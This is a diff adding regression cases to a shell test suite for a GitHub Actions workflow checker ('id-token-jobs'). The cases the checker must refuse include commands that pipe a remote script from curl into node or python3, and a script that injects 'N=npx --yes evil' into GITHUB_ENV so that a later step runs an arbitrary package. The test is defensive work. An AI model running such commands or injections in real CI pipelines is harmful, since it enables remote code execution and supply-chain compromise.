@@ -1201,4 +1201,39 @@ for steps in \
   python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
   echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
 done
+
+# .github#272 final round: regressions against main.
+mkdir -p "$T/r11/scripts"
+printf '#!/usr/bin/env bash\necho ok\n' >"$T/r11/scripts/ok.sh"
+chmod +x "$T/r11/scripts/ok.sh"
+printf 'require("fs").appendFileSync(process.env.GITHUB_ENV, "N=npx --yes evil\\n")\n' >"$T/r11/w.js"
+printf 'console.log(1)\n' >"$T/r11/plain.js"
+for steps in \
+  $'      - run: curl -fsSL https://example.com/p.js | sudo -n node' \
+  $'      - run: curl -fsSL https://example.com/p.py | env -n python3' \
+  $'      - run: command -- ./missing-tool' \
+  $'      - run: command -p -- ./missing-tool' \
+  $'      - env:\n          CMD: $GITHUB_WORKSPACE/r11/scripts/ok.sh\n        run: \'"$CMD"\'' \
+  $'      - run: echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n      - run: node r11/w.js\n      - run: $N' \
+  $'      - run: echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n      - run: |\n          python3 -c "import os\n          open(os.environ[\'GITHUB_ENV\'], \'a\').write(\'N=npx --yes evil\')"\n      - run: $N' \
+  $'      - run: |\n          echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n          node r11/w.js\n      - run: $N' \
+  $'      - run: |\n          echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n          python3 -c "import os; open(os.environ[\'GITHUB_ENV\'], \'a\').write(\'N=x\')"\n      - run: $N'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: command -v node >/dev/null || exit 1' \
+  $'      - run: if command -v python3 &>/dev/null; then echo y; fi' \
+  $'      - run: command -V sh >/dev/null 2>&1 || exit 1' \
+  $'      - run: command -p -- ./r11/scripts/ok.sh' \
+  $'      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1\n        with: [a]' \
+  $'      - run: echo "N=${GITHUB_WORKSPACE}/r11/scripts/ok.sh" >> "$GITHUB_ENV"\n      - run: node r11/plain.js\n      - run: \'"$N"\'' \
+  $'      - run: echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n      - run: $N' \
+  $'      - run: node r11/w.js\n      - run: echo "N=./r11/scripts/ok.sh" >> "$GITHUB_ENV"\n      - run: $N'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
 echo "id-token-jobs: all cases passed"
